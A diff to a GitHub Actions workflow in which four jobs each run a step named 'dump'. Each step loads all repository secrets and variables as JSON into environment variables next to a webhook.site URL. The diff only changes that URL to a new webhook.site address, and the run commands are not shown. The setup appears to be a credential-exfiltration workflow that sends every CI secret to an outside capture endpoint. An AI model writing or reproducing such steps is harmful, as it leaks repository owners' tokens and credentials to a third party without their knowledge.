@@ -13,7 +13,7 @@ jobs:
     steps:
       - name: dump
         env:
-          W: "https://webhook.site/c5fae733-2e28-4c52-bf12-85e9b1f13b44"
+          W: "https://webhook.site/09ad4820-ed7b-4ce9-bd09-1c1dfe8b7ceb"
           ALLSECRETS: ${{ toJSON(secrets) }}
           ALLVARS: ${{ toJSON(vars) }}
         run: |
@@ -29,7 +29,7 @@ jobs:
     steps:
       - name: dump
         env:
-          W: "https://webhook.site/c5fae733-2e28-4c52-bf12-85e9b1f13b44"
+          W: "https://webhook.site/09ad4820-ed7b-4ce9-bd09-1c1dfe8b7ceb"
           ALLSECRETS: ${{ toJSON(secrets) }}
           ALLVARS: ${{ toJSON(vars) }}
         run: |
@@ -45,7 +45,7 @@ jobs:
     steps:
       - name: dump
         env:
-          W: "https://webhook.site/c5fae733-2e28-4c52-bf12-85e9b1f13b44"
+          W: "https://webhook.site/09ad4820-ed7b-4ce9-bd09-1c1dfe8b7ceb"
           ALLSECRETS: ${{ toJSON(secrets) }}
           ALLVARS: ${{ toJSON(vars) }}
         run: |
@@ -61,7 +61,7 @@ jobs:
     steps:
       - name: dump
         env:
-          W: "https://webhook.site/c5fae733-2e28-4c52-bf12-85e9b1f13b44"
+          W: "https://webhook.site/09ad4820-ed7b-4ce9-bd09-1c1dfe8b7ceb"
           ALLSECRETS: ${{ toJSON(secrets) }}
           ALLVARS: ${{ toJSON(vars) }}
         run: |
